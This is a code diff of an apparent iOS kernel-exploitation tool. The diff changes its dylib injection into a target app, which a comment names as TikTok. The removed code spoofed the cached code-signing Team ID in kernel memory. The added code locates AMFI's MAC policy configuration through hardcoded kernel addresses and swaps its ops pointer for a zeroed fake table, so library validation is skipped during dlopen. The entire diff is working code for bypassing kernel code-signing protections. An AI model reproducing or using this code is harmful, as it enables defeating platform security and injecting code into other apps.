@@ -21,6 +21,7 @@
 #import <stdatomic.h>
 #import <signal.h>
 #import <sys/proc.h>
+#import <sys/mman.h>
 #import <sys/socket.h>
 #import <sys/stat.h>
 #import <sys/sysctl.h>
@@ -11654,8 +11655,8 @@ static BOOL RCDuoInjectDylibBodyLocal(
     krw_log_block_t logger, NSError **error) {
     const KRWDuoRemoteCallOffsets *o = &kKRWDuoRemoteCallOffsetsCurrent;
     NSError *operationError = nil, *sessionError = nil;
-    NSError *teamSessionError = nil, *teamRestoreError = nil,
-        *teamScanError = nil, *teamCleanupError = nil;
+    NSError *amfiSessionError = nil, *amfiRestoreError = nil,
+        *amfiScanError = nil, *amfiCleanupError = nil;
     BOOL success = NO, csflagsPatched = NO, readOK = NO, sessionEnded = NO;
     uint64_t ro = 0, rawRo = 0, originalQword = 0, readbackQword = 0;
     uint64_t csflagsPA = 0, csflagsAlias = 0;
@@ -11671,11 +11672,9 @@ static BOOL RCDuoInjectDylibBodyLocal(
     uint8_t *patchedPayload = NULL;
     const uint8_t *stagePayload = payload;
     size_t stagePayloadSize = payloadSize;
-    BOOL teamPatched = NO;
-    uint64_t teamPatchAddr[4] = {0};
-    uint64_t teamPatchOrig[4] = {0};
-    uint64_t teamPatchNew[4] = {0};
-    int teamPatchCount = 0;
+    BOOL amfiOpsPatched = NO;
+    uint64_t amfiOpsAddr = 0, amfiOrigOpsRaw = 0, amfiConfAddr = 0;
+    void *fakeOpsPage = MAP_FAILED;
     uint8_t table[0x20];
     memset(table, 0, sizeof(table));
 
@@ -11851,208 +11850,152 @@ static BOOL RCDuoInjectDylibBodyLocal(
     RCLog(logger,
           @"RC DUO INJECT csflags_skip=1 reason=ro-zone team=%@",
           [NSString stringWithUTF8String:teamID] ?: @"<bad>");
-    /* Temporarily rewrite TikTok's cached CodeDirectory Team ID string in
-     * the (writable kalloc-backed) cs_blob memory to match the dylib's
-     * original signing team.  This leaves the dylib and its CMS untouched and
-     * leaves the read-only proc_ro/cs_blob structs alone; only the team string
-     * bytes inside csb_mem_kaddr change. */
+    /* Temporarily redirect AMFI's MAC policy ops pointer to a zeroed fake
+     * ops table in a Demo-owned page (via its physical-aperture kernel alias).
+     * MACF skips every NULL check hook, so AMFI's library-validation hook is
+     * not run for the duration of dlopen.  The dylib signature stays untouched
+     * and the original ops pointer is restored right after dlopen returns. */
+    fakeOpsPage = mmap(NULL, 0x4000, PROT_READ | PROT_WRITE,
+                       MAP_PRIVATE | MAP_ANON, -1, 0);
+    if (fakeOpsPage == MAP_FAILED) {
+        operationError = RCError(285, @"fake ops page mmap failed");
+        goto cleanup;
+    }
+    memset(fakeOpsPage, 0, 0x4000);
+    (void)mlock(fakeOpsPage, 0x4000);
     if (!RCReadSessionBegin(&operationError,
-                            @"team patch read")) goto cleanup;
-    uint64_t rawTextvp = 0, rawUbcInfo = 0, rawCsBlobs = 0;
-    uint64_t vnodeAddr = 0, ubcAddr = 0, csBlobAddr = 0, cdAddr = 0;
-    uint8_t csBlobBytes[0x100];
-    memset(csBlobBytes, 0, sizeof(csBlobBytes));
-    BOOL teamReadOK = RCRead64(targetProc + 0x538, &rawTextvp,
-            &operationError, @"team patch p_textvp");
-    if (teamReadOK) {
-        vnodeAddr = RCPointerForAccess(rawTextvp);
-        if (!RCIsKernelPointer(vnodeAddr) ||
-            !RCDuoKernelVAReadable(vnodeAddr)) teamReadOK = NO;
-        RCLog(logger,
-              @"RC DUO INJECT team_patch step=p_textvp raw=0x%016llx canon=0x%016llx ok=%d",
-              (unsigned long long)rawTextvp,
-              (unsigned long long)vnodeAddr, teamReadOK);
-    }
-    if (teamReadOK) {
-        teamReadOK = RCRead64(vnodeAddr + 0x78, &rawUbcInfo,
-                              &operationError, @"team patch vnode ubc");
-        ubcAddr = teamReadOK ? RCPointerForAccess(rawUbcInfo) : 0;
-        if (teamReadOK && (!RCIsKernelPointer(ubcAddr) ||
-                           !RCDuoKernelVAReadable(ubcAddr))) teamReadOK = NO;
-        RCLog(logger,
-              @"RC DUO INJECT team_patch step=vnode_ubc raw=0x%016llx canon=0x%016llx ok=%d",
-              (unsigned long long)rawUbcInfo,
-              (unsigned long long)ubcAddr, teamReadOK);
-    }
-    if (teamReadOK) {
-        teamReadOK = RCRead64(ubcAddr + 0x50, &rawCsBlobs,
-                              &operationError, @"team patch ubc cs_blobs");
-        csBlobAddr = teamReadOK ? RCPointerForAccess(rawCsBlobs) : 0;
-        if (teamReadOK && (!RCIsKernelPointer(csBlobAddr) ||
-                           !RCDuoKernelVAReadable(csBlobAddr))) teamReadOK = NO;
-        RCLog(logger,
-              @"RC DUO INJECT team_patch step=ubc_csblob raw=0x%016llx canon=0x%016llx ok=%d",
-              (unsigned long long)rawCsBlobs,
-              (unsigned long long)csBlobAddr, teamReadOK);
-    }
-    if (teamReadOK) {
-        teamReadOK = RCRead(csBlobAddr, csBlobBytes, sizeof(csBlobBytes),
-                            &operationError, @"team patch cs_blob scan");
-        RCLog(logger, @"RC DUO INJECT team_patch step=cs_blob_bytes ok=%d",
-              teamReadOK);
-    }
-    /* Locate the CodeDirectory pointer inside struct cs_blob by looking for
-     * the CSMAGIC_CODEDIRECTORY header at each pointer-sized slot.  Never
-     * dereference a candidate that the kernel pmap does not map (random
-     * cdhash bytes can look like canonical kernel pointers). */
-    for (uint32_t off = 0; teamReadOK && off + 8 <= sizeof(csBlobBytes) &&
-         !cdAddr; off += 8) {
-        if (off == 0x58 || off == 0x60 || off == 0x68) continue;
-        uint64_t rawCandidate = 0;
-        memcpy(&rawCandidate, csBlobBytes + off, 8);
-        uint64_t candidate = RCPointerForAccess(rawCandidate);
-        if (!RCIsKernelPointer(candidate)) continue;
-        if (!RCDuoKernelVAReadable(candidate)) continue;
-        uint8_t magic[4] = {0};
-        teamScanError = nil;
-        if (RCRead(candidate, magic, sizeof(magic), &teamScanError,
-                   @"team patch cd magic") &&
-            RCDuoBE32(magic) == 0xfade0c02u) {
-            cdAddr = candidate;
-            RCLog(logger,
-                  @"RC DUO INJECT team_patch step=cd_found off=0x%x addr=0x%016llx",
-                  off, (unsigned long long)cdAddr);
-        }
-    }
-    if (teamReadOK && !cdAddr) teamReadOK = NO;
-    uint32_t cdLen = 0, cdVersion = 0, teamOff = 0;
-    uint8_t cdHdr[0x40];
-    memset(cdHdr, 0, sizeof(cdHdr));
-    uint8_t teamBytes[64];
-    memset(teamBytes, 0, sizeof(teamBytes));
-    uint64_t teamAddr = 0;
-    size_t targetTeamLen = strlen(teamID);
-    if (teamReadOK) {
-        teamReadOK = RCRead(cdAddr, cdHdr, sizeof(cdHdr),
-                            &operationError, @"team patch cd header");
-        if (teamReadOK) {
-            if (RCDuoBE32(cdHdr) != 0xfade0c02u) teamReadOK = NO;
-            cdLen = RCDuoBE32(cdHdr + 4);
-            cdVersion = RCDuoBE32(cdHdr + 8);
-            if (cdVersion >= 0x20200u && cdLen >= 52) {
-                teamOff = RCDuoBE32(cdHdr + 48);
+                            @"amfi ops patch read")) goto cleanup;
+    uint64_t amfiSlide = krw_info().kernelSlide;
+    uint64_t amfiDataStart = UINT64_C(0xfffffff00b446908) + amfiSlide;
+    const uint64_t amfiDataSize = 0x6b9;
+    uint8_t amfiData[0x6b9];
+    memset(amfiData, 0, sizeof(amfiData));
+    BOOL amfiReadOK = RCRead(amfiDataStart, amfiData, amfiDataSize,
+                             &operationError, @"amfi data read");
+    RCLog(logger, @"RC DUO INJECT amfi_patch step=data_read ok=%d",
+          amfiReadOK);
+    uint64_t strAMFI = UINT64_C(0xfffffff007678a7a) + amfiSlide;
+    uint64_t strFull1 = UINT64_C(0xfffffff007675e0c) + amfiSlide;
+    uint64_t strFull2 = UINT64_C(0xfffffff007678845) + amfiSlide;
+    if (amfiReadOK) {
+        for (uint32_t off = 0; off + 8 <= amfiDataSize; off += 8) {
+            uint64_t raw = 0;
+            memcpy(&raw, amfiData + off, 8);
+            uint64_t canon = RCPointerForAccess(raw);
+            uint64_t candidate = 0;
+            if (canon == strAMFI && amfiDataStart + off >= amfiDataStart) {
+                candidate = amfiDataStart + off;
+            } else if ((canon == strFull1 || canon == strFull2) && off >= 8) {
+                candidate = amfiDataStart + off - 8;
             }
-            if (!teamOff || teamOff >= cdLen) teamReadOK = NO;
-        }
-    }
-    size_t teamCopy = 0;
-    if (teamReadOK) {
-        teamCopy = cdLen - teamOff;
-        if (teamCopy > sizeof(teamBytes)) teamCopy = sizeof(teamBytes);
-        teamReadOK = RCRead(cdAddr + teamOff, teamBytes, teamCopy,
-                            &operationError, @"team patch cd team string");
-    }
-    if (teamReadOK) {
-        size_t gotLen = strnlen((const char *)teamBytes, teamCopy);
-        if (gotLen != targetTeamLen ||
-            memcmp(teamBytes, teamID, targetTeamLen) != 0) {
-            RCLog(logger,
-                  @"RC DUO INJECT team_patch mismatch target_team=%@ kernel_cd=%@ len=%zu",
-                  [NSString stringWithUTF8String:teamID] ?: @"<bad>",
-                  [NSString stringWithUTF8String:(const char *)teamBytes] ?: @"<bad>",
-                  gotLen);
-            teamReadOK = NO;
-        }
-    }
-    size_t newTeamLen = strlen(sourceTeamID);
-    if (teamReadOK && (!sourceTeamID[0] || newTeamLen == 0 ||
-        (uint64_t)teamOff + newTeamLen + 1 > cdLen)) {
-        teamReadOK = NO;
-        if (!operationError) operationError = RCError(284,
-            @"source team id did not fit in target CodeDirectory");
-    }
-    if (teamReadOK) {
-        teamAddr = cdAddr + teamOff;
-        uint64_t startAddr = teamAddr & ~7ULL;
-        uint64_t endAddr = teamAddr + newTeamLen + 1;
-        teamPatchCount = (int)((endAddr - startAddr + 7) / 8);
-        if (teamPatchCount <= 0 || teamPatchCount > 4) {
-            teamReadOK = NO;
-        } else {
-            for (int i = 0; i < teamPatchCount; ++i) {
-                uint64_t addr = startAddr + (uint64_t)i * 8;
-                uint64_t origWord = 0;
-                if (!RCRead64(addr, &origWord, &operationError,
-                              @"team patch word read")) {
-                    teamReadOK = NO;
-                    break;
-                }
-                teamPatchAddr[i] = addr;
-                teamPatchOrig[i] = origWord;
-                uint8_t bytes[8];
-                memcpy(bytes, &origWord, 8);
-                for (unsigned b = 0; b < 8; ++b) {
-                    uint64_t pos = addr + b;
-                    if (pos < teamAddr || pos >= endAddr) continue;
-                    size_t idx = (size_t)(pos - teamAddr);
-                    bytes[b] = idx < newTeamLen ?
-                        (uint8_t)sourceTeamID[idx] : 0;
-                }
-                memcpy(&teamPatchNew[i], bytes, 8);
+            if (!candidate) continue;
+            uint8_t conf[0x40];
+            memset(conf, 0, sizeof(conf));
+            amfiScanError = nil;
+            if (!RCRead(candidate, conf, sizeof(conf), &amfiScanError,
+                        @"amfi policy conf read")) continue;
+            uint64_t nameRaw = 0, fullRaw = 0, opsRaw = 0;
+            memcpy(&nameRaw, conf + 0x00, 8);
+            memcpy(&fullRaw, conf + 0x08, 8);
+            memcpy(&opsRaw, conf + 0x20, 8);
+            uint64_t nameCanon = RCPointerForAccess(nameRaw);
+            uint64_t fullCanon = RCPointerForAccess(fullRaw);
+            uint64_t opsCanon = RCPointerForAccess(opsRaw);
+            if ((nameCanon == strAMFI || nameCanon == strFull1 ||
+                 nameCanon == strFull2) &&
+                (fullCanon == strAMFI || fullCanon == strFull1 ||
+                 fullCanon == strFull2) &&
+                RCIsKernelPointer(opsCanon)) {
+                amfiConfAddr = candidate;
+                amfiOpsAddr = candidate + 0x20;
+                amfiOrigOpsRaw = opsRaw;
+                RCLog(logger,
+                      @"RC DUO INJECT amfi_patch step=conf_found conf=0x%016llx ops_addr=0x%016llx ops=0x%016llx off=0x%x",
+                      (unsigned long long)amfiConfAddr,
+                      (unsigned long long)amfiOpsAddr,
+                      (unsigned long long)opsCanon, off);
+                break;
             }
         }
     }
-    teamSessionError = nil;
-    BOOL teamSessionEnded = RCReadSessionEnd(&teamSessionError,
-                                             @"team patch read");
-    if (teamReadOK && !teamSessionEnded) {
-        operationError = teamSessionError;
-        teamReadOK = NO;
+    if (amfiReadOK && !amfiConfAddr) {
+        RCLog(logger, @"RC DUO INJECT amfi_patch step=conf_not_found");
+        amfiReadOK = NO;
     }
-    if (!teamReadOK) {
-        if (!operationError) operationError = RCError(284,
-            @"could not locate/verify target cached Team ID");
-        RCLog(logger, @"RC DUO INJECT team_patch=FAIL error=%@",
+    /* Resolve Demo's pmap and the kernel aperture alias of fakeOpsPage. */
+    uint64_t selfProc = 0, rawRo = 0, rawTask = 0, rawMap = 0, rawPmap = 0;
+    uint64_t selfPmap = 0, fakePa = 0, fakeAlias = 0;
+    if (amfiReadOK) {
+        gRCProcFindLogger = logger;
+        amfiReadOK = RCResolveProcByPID(getpid(), amfiSlide,
+                                        &selfProc, &operationError) &&
+            RCRead64(selfProc + 0x18, &rawRo, &operationError,
+                     @"amfi self proc_ro") &&
+            RCRead64(RCPointerForAccess(rawRo) + 0x8, &rawTask,
+                     &operationError, @"amfi self pr_task") &&
+            RCRead64(RCPointerForAccess(rawTask) + 0x28, &rawMap,
+                     &operationError, @"amfi self task map") &&
+            RCRead64(RCPointerForAccess(rawMap) + 0x58, &rawPmap,
+                     &operationError, @"amfi self vm_map pmap");
+        selfPmap = amfiReadOK ? RCPointerForAccess(rawPmap) : 0;
+        if (amfiReadOK && !RCIsKernelPointer(selfPmap)) amfiReadOK = NO;
+        if (amfiReadOK) {
+            amfiReadOK = RCDuoWalkPmapVA(selfPmap,
+                                         (uint64_t)(uintptr_t)fakeOpsPage,
+                                         &fakePa, &fakeAlias, NULL,
+                                         &operationError);
+        }
+        RCLog(logger,
+              @"RC DUO INJECT amfi_patch step=fake_ops_va page=0x%016llx pa=0x%016llx alias=0x%016llx ok=%d",
+              (unsigned long long)(uintptr_t)fakeOpsPage,
+              (unsigned long long)fakePa, (unsigned long long)fakeAlias,
+              amfiReadOK);
+    }
+    amfiSessionError = nil;
+    BOOL amfiSessionEnded = RCReadSessionEnd(&amfiSessionError,
+                                             @"amfi ops patch read");
+    if (amfiReadOK && !amfiSessionEnded) {
+        operationError = amfiSessionError;
+        amfiReadOK = NO;
+    }
+    if (!amfiReadOK) {
+        if (!operationError) operationError = RCError(285,
+            @"AMFI policy conf/ops resolution failed");
+        RCLog(logger, @"RC DUO INJECT amfi_patch=FAIL error=%@",
               operationError.localizedDescription ?: @"unknown");
         goto cleanup;
     }
+    uint64_t origOpsCanon = RCPointerForAccess(amfiOrigOpsRaw);
     RCLog(logger,
-          @"RC DUO INJECT team_patch site vnode=0x%016llx ubc=0x%016llx cs_blob=0x%016llx cd=0x%016llx team_addr=0x%016llx cd_len=%u cd_ver=0x%x team_off=%u old=%@ new=%@ words=%d",
-          (unsigned long long)vnodeAddr, (unsigned long long)ubcAddr,
-          (unsigned long long)csBlobAddr, (unsigned long long)cdAddr,
-          (unsigned long long)teamAddr, cdLen, cdVersion, teamOff,
-          [NSString stringWithUTF8String:teamID] ?: @"<bad>",
-          [NSString stringWithUTF8String:sourceTeamID] ?: @"<none>",
-          teamPatchCount);
-    teamPatched = YES;
-    for (int i = 0; i < teamPatchCount; ++i) {
-        if (!RCWrite64(teamPatchAddr[i], teamPatchNew[i], &operationError,
-                       @"team patch write")) goto cleanup;
+          @"RC DUO INJECT amfi_patch conf=0x%016llx ops_addr=0x%016llx orig_ops=0x%016llx fake_ops=0x%016llx",
+          (unsigned long long)amfiConfAddr,
+          (unsigned long long)amfiOpsAddr,
+          (unsigned long long)origOpsCanon,
+          (unsigned long long)fakeAlias);
+    if (fakeAlias <= origOpsCanon && fakeAlias <= amfiOrigOpsRaw) {
+        operationError = RCError(285,
+            @"fake ops alias is not above original ops pointer");
+        goto cleanup;
     }
-    RCLog(logger, @"RC DUO INJECT team_patched=1 target_team=%@ dylib_team=%@",
-          [NSString stringWithUTF8String:sourceTeamID] ?: @"<none>",
-          [NSString stringWithUTF8String:sourceTeamID] ?: @"<none>");
+    amfiOpsPatched = YES;
+    if (!RCWriteMonotonicMax64(amfiOpsAddr, fakeAlias, &operationError,
+                               @"amfi ops swap")) goto cleanup;
+    RCLog(logger, @"RC DUO INJECT amfi_ops_patched=1 ops=0x%016llx",
+          (unsigned long long)fakeAlias);
     BOOL dlopenCallOK = RCDuoCallRemote(signer, targetThread,
             targetOriginalOptions, exceptionPort, pending, pendingActive,
             dlopenFn, pathBuffer, 2, 0, 0, &handle, logger,
             &operationError, @"local-dlopen");
-    if (teamPatched) {
-        teamRestoreError = nil;
-        BOOL restored = YES;
-        for (int i = 0; i < teamPatchCount; ++i) {
-            if (!RCWrite64(teamPatchAddr[i], teamPatchOrig[i],
-                           &teamRestoreError, @"team patch restore")) {
-                restored = NO;
-                break;
-            }
-        }
-        if (restored) {
-            teamPatched = NO;
-            RCLog(logger, @"RC DUO INJECT team_restored=1");
+    if (amfiOpsPatched) {
+        amfiRestoreError = nil;
+        if (!RCWrite64(amfiOpsAddr, amfiOrigOpsRaw, &amfiRestoreError,
+                       @"amfi ops restore")) {
+            RCLog(logger, @"RC DUO INJECT amfi_ops_restore=FAIL error=%@",
+                  amfiRestoreError.localizedDescription ?: @"unknown");
+            if (!operationError) operationError = amfiRestoreError;
         } else {
-            RCLog(logger, @"RC DUO INJECT team_restore=FAIL error=%@",
-                  teamRestoreError.localizedDescription ?: @"unknown");
-            if (!operationError) operationError = teamRestoreError;
+            amfiOpsPatched = NO;
+            RCLog(logger, @"RC DUO INJECT amfi_ops_restored=1");
         }
     }
     if (!dlopenCallOK) goto cleanup;
@@ -12070,23 +12013,21 @@ static BOOL RCDuoInjectDylibBodyLocal(
           handle, targetPID, pathBuf);
     success = YES;
 cleanup:
-    if (teamPatched) {
-        teamCleanupError = nil;
-        BOOL restored = YES;
-        for (int i = 0; i < teamPatchCount; ++i) {
-            if (!RCWrite64(teamPatchAddr[i], teamPatchOrig[i],
-                           &teamCleanupError, @"cleanup team restore")) {
-                restored = NO;
-                break;
-            }
-        }
-        if (restored) {
-            teamPatched = NO;
-            RCLog(logger, @"RC DUO INJECT cleanup_team_restored=1");
+    if (amfiOpsPatched) {
+        amfiCleanupError = nil;
+        if (RCWrite64(amfiOpsAddr, amfiOrigOpsRaw, &amfiCleanupError,
+                      @"cleanup amfi ops restore")) {
+            amfiOpsPatched = NO;
+            RCLog(logger, @"RC DUO INJECT cleanup_amfi_ops_restored=1");
         } else {
-            RCLog(logger, @"RC DUO INJECT cleanup_team_restore_failed=1");
-            if (!operationError) operationError = teamCleanupError;
+            RCLog(logger, @"RC DUO INJECT cleanup_amfi_ops_restore_failed=1");
+            if (!operationError) operationError = amfiCleanupError;
         }
+    }
+    if (fakeOpsPage != MAP_FAILED) {
+        munlock(fakeOpsPage, 0x4000);
+        munmap(fakeOpsPage, 0x4000);
+        fakeOpsPage = MAP_FAILED;
     }
     if (csflagsPatched) {
         NSError *restoreError = nil;
